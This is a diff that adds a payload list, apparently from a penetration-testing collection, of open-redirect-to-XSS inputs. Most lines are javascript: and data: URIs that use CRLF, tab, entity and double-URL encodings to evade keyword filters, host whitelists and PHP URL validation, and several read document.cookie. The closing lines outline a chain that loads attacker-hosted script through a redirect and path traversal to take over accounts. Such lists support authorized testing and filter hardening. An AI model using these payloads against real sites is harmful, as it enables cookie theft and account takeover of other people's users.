@@ -1,0 +1,56 @@
+# Open-redirect -> XSS: javascript:/data: destinations that fire on navigation.
+# Only where the redirect sink accepts a scheme other than http(s) (client-side location=, some servers).
+
+# --- basic ---
+javascript:alert(1)
+javascript:alert(document.domain)
+javascript:confirm(1)
+javascript:prompt(1)
+
+# --- CRLF / newline / tab splits to beat "javascript" word filters ---
+java%0d%0ascript%0d%0a:alert(0)
+java%0ascript:alert(1)
+java%00script:alert(1)
+%09Jav%09ascript:alert(document.domain)
+/%09/javascript:alert(1)
+//%5cjavascript:alert(1)
+/%5cjavascript:alert(1)
+\j\av\a\s\cr\i\pt\:\a\l\ert\(1\)
+<>javascript:alert(1)
+
+# --- javascript:// comment trick (JS treats // as line comment; needs a newline after) ---
+# double URL-encoding of %0A -> %250A. Also bypasses PHP FILTER_VALIDATE_URL.
+javascript://%250Aalert(1)
+javascript://%250Aalert(1)//?1
+javascript://%250A1?alert(1):0
+javascript://%0aalert(1)
+
+# --- whitelist smuggled into the comment (target requires a trusted host) ---
+javascript://whitelisted.com/%0aalert(1)
+javascript://https://whitelisted.com/?z=%0Aalert(1)
+jaVAscript://whitelisted.com//%0d%0aalert(1);//
+javascript://whitelisted.com?%a0alert%281%29
+javascripT://anything%0D%0A%0D%0Awindow.alert(document.cookie)
+
+# --- entity / percent-entity encoded 'javascript' ---
+java&tab;script:alert(1)
+&#37&#54&#49lert(1)                       # in javascript:...lert(1)
+%26%2302java%26%23115cript:alert(document.domain)
+javascript:%61lert(1)
+javascript%3avar{a%3aonerror}%3d{a%3aalert}%3bthrow%2520document.cookie
+/x:1/:///%01javascript:alert(document.cookie)/
+";alert(0);//
+
+# --- data: URI variant ---
+data:text/html,<script>alert(document.domain)</script>
+data:text/html;base64,PHNjcmlwdD5hbGVydChkb2N1bWVudC5kb21haW4pPC9zY3JpcHQ+
+
+# --- DOM-based open-redirect exploit shape (url= reflected into location.href) ---
+# https://target/post?postId=4&url=https://YOUR-EXPLOIT-SERVER/
+
+# --- fragment-smuggling + client-side traversal chain (Grafana-style), pattern only ---
+# server ignores URL.Fragment, then rebuilds Location from raw string:
+#   ?redirectTo=/%23/..//\//attacker.com
+# SPA decodes-to-validate but returns original -> encoded ../ survives:
+#   /dashboard/script/%253f%2f..%2f..%2f..%2f..%2f..%2fuser/auth-tokens/rotate
+# full chain -> script loader fetches attacker JS (serve with permissive CORS) -> XSS/ATO
